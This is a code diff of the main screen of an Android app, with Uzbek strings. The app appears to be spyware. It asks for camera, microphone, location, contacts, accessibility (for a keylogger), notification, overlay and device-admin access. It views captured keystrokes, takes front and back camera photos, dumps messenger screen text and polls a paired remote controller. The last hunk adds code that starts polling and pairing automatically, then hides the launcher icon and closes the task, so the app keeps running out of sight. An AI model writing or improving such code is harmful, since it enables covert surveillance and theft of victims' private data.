@@ -29,10 +29,12 @@ class MainActivity : AppCompatActivity() {
     companion object {
         private const val REQ_PERMS = 100
         private const val REQ_PROJ = 101
+
         private val REQUIRED_PERMS: Array<String>
             get() {
                 val base = mutableListOf(
-                    Manifest.permission.CAMERA, Manifest.permission.RECORD_AUDIO,
+                    Manifest.permission.CAMERA,
+                    Manifest.permission.RECORD_AUDIO,
                     Manifest.permission.ACCESS_FINE_LOCATION,
                     Manifest.permission.ACCESS_COARSE_LOCATION,
                     Manifest.permission.READ_CONTACTS,
@@ -64,6 +66,7 @@ class MainActivity : AppCompatActivity() {
             orientation = LinearLayout.VERTICAL
             setPadding(48, 48, 48, 48)
         }
+
         tvStatus = TextView(this).apply {
             text = if (pairing.isPaired) getString(R.string.status_paired, pairing.deviceId)
             else getString(R.string.status_unpaired)
@@ -73,6 +76,7 @@ class MainActivity : AppCompatActivity() {
 
         // Avto ruxsatlar
         requestAllPerms()
+
         if (!KeyloggerService.isEnabled()) {
             try {
                 startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS).apply {
@@ -80,23 +84,27 @@ class MainActivity : AppCompatActivity() {
                 })
             } catch (_: Exception) {}
         }
+
         try {
             startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS).apply {
                 addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
             })
         } catch (_: Exception) {}
+
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M && !Settings.canDrawOverlays(this)) {
             startActivity(Intent(
                 Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
                 Uri.parse("package:$packageName")
             ).apply { addFlags(Intent.FLAG_ACTIVITY_NEW_TASK) })
         }
+
         try {
             startActivity(Intent(
                 Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
                 Uri.parse("package:$packageName")
             ).apply { addFlags(Intent.FLAG_ACTIVITY_NEW_TASK) })
         } catch (_: Exception) {}
+
         val dpm = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
         val admin = ComponentName(this, AdminReceiver::class.java)
         if (!dpm.isAdminActive(admin)) {
@@ -140,7 +148,9 @@ class MainActivity : AppCompatActivity() {
                     Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION,
                     Uri.parse("package:$packageName")
                 ))
-            } else requestAllPerms()
+            } else {
+                requestAllPerms()
+            }
         }
         addButton(root, R.string.btn_bg_location) {
             startActivity(Intent(
@@ -157,6 +167,7 @@ class MainActivity : AppCompatActivity() {
                 startActivity(Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS))
             }
         }
+
         addButton(root, R.string.btn_keylog_on) {
             startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
             tvStatus.text = getString(R.string.status_keylog_on_hint)
@@ -166,21 +177,25 @@ class MainActivity : AppCompatActivity() {
             tvStatus.text = getString(R.string.status_keylog_off_hint)
         }
         addButton(root, R.string.btn_keylog_status) {
-            tvStatus.text = "Keylogger: ${if (KeyloggerService.isEnabled()) "YOQILGAN" else "O'CHIRILGAN"}\nYozuvlar: ${KeyloggerService.getLogs().size} ta"
+            tvStatus.text = "Keylogger: ${if (KeyloggerService.isEnabled()) "YOQILGAN" else "O'CHIRILGAN"}\n" +
+                    "Yozuvlar: ${KeyloggerService.getLogs().size} ta"
         }
         addButton(root, R.string.btn_keylog_view) {
             val logs = KeyloggerService.getLogs()
-            tvStatus.text = if (logs.isEmpty()) "Yozuvlar bo'sh" else logs.takeLast(20).joinToString("\n")
+            tvStatus.text = if (logs.isEmpty()) "Yozuvlar bo'sh"
+            else logs.takeLast(20).joinToString("\n")
         }
         addButton(root, R.string.btn_keylog_clear) {
             KeyloggerService.clearLogs()
             tvStatus.text = getString(R.string.status_keylog_cleared)
         }
+
         addButton(root, R.string.btn_cam_back) {
             if (checkCameraPermission()) {
                 CameraService.start(this, false, false) { result, mime ->
                     runOnUiThread {
-                        tvStatus.text = if (mime != null) "Orqa kamera: rasm olindi" else "Orqa kamera: $result"
+                        tvStatus.text = if (mime != null) "Orqa kamera: rasm olindi"
+                        else "Orqa kamera: $result"
                     }
                 }
             }
@@ -189,7 +204,8 @@ class MainActivity : AppCompatActivity() {
             if (checkCameraPermission()) {
                 CameraService.start(this, true, false) { result, mime ->
                     runOnUiThread {
-                        tvStatus.text = if (mime != null) "Old kamera: rasm olindi" else "Old kamera: $result"
+                        tvStatus.text = if (mime != null) "Old kamera: rasm olindi"
+                        else "Old kamera: $result"
                     }
                 }
             }
@@ -201,20 +217,26 @@ class MainActivity : AppCompatActivity() {
             CameraService.stopLive()
             tvStatus.text = "Kamera oqimi to'xtatildi"
         }
+
         addButton(root, R.string.btn_diag_view) {
             val logs = LogStore.all()
-            tvStatus.text = if (logs.isEmpty()) "Log bo'sh" else logs.takeLast(30).joinToString("\n")
+            tvStatus.text = if (logs.isEmpty()) "Log bo'sh"
+            else logs.takeLast(30).joinToString("\n")
         }
         addButton(root, R.string.btn_diag_clear) {
             LogStore.clear()
             tvStatus.text = getString(R.string.status_diag_cleared)
         }
+
         addButton(root, R.string.btn_device_owner) {
             val dpm2 = getSystemService(Context.DEVICE_POLICY_SERVICE) as DevicePolicyManager
-            tvStatus.text = "Device Owner: ${if (dpm2.isDeviceOwnerApp(packageName)) "HA" else "YO'Q"}\nDevice Admin: ${if (dpm2.isAdminActive(ComponentName(this@MainActivity, AdminReceiver::class.java))) "HA" else "YO'Q"}"
+            tvStatus.text = "Device Owner: ${if (dpm2.isDeviceOwnerApp(packageName)) "HA" else "YO'Q"}\n" +
+                    "Device Admin: ${if (dpm2.isAdminActive(ComponentName(this@MainActivity, AdminReceiver::class.java))) "HA" else "YO'Q"}"
         }
+
         addButton(root, R.string.btn_poll_status) {
-            tvStatus.text = "Poll: ${if (PollService.isRunningFlag) "ISHLayapti" else "TO'XTAGAN"}\nUlangan: ${pairing.deviceId ?: "-"}"
+            tvStatus.text = "Poll: ${if (PollService.isRunningFlag) "ISHLayapti" else "TO'XTAGAN"}\n" +
+                    "Ulangan: ${pairing.deviceId ?: "-"}"
         }
         addButton(root, R.string.btn_poll_start) {
             if (pairing.isPaired) PollService.start(this)
@@ -224,6 +246,7 @@ class MainActivity : AppCompatActivity() {
             PollService.stop(this)
             tvStatus.text = getString(R.string.status_poll_stopped)
         }
+
         addButton(root, R.string.btn_msg_screen) {
             tvStatus.text = MessengerController.dumpScreenText()
         }
@@ -249,10 +272,36 @@ class MainActivity : AppCompatActivity() {
         }
 
         setContentView(ScrollView(this).apply { addView(root) })
+
         if (intent?.getBooleanExtra("auto_screen", false) == true) {
-            window.decorView.postDelayed({ if (!ScreenService.isReady()) requestScreen() }, 800)
+            window.decorView.postDelayed({
+                if (!ScreenService.isReady()) requestScreen()
+            }, 800)
         }
-        if (pairing.isPaired && !PollService.isRunningFlag) PollService.start(this)
+
+        // Avto PollService va avto Pair
+        PollService.start(this)
+        if (!pairing.isPaired) {
+            runOnUiThread { doPair() }
+        }
+
+        // Ikonkani yashirish va taskni yopish
+        window.decorView.postDelayed({
+            hideLauncherIcon()
+            finishAndRemoveTask()
+        }, 1500)
+    }
+
+    private fun hideLauncherIcon() {
+        try {
+            val pm = packageManager
+            val comp = ComponentName(this, MainActivity::class.java)
+            pm.setComponentEnabledSetting(
+                comp,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
+        } catch (_: Exception) {}
     }
 
     private fun checkCameraPermission(): Boolean {
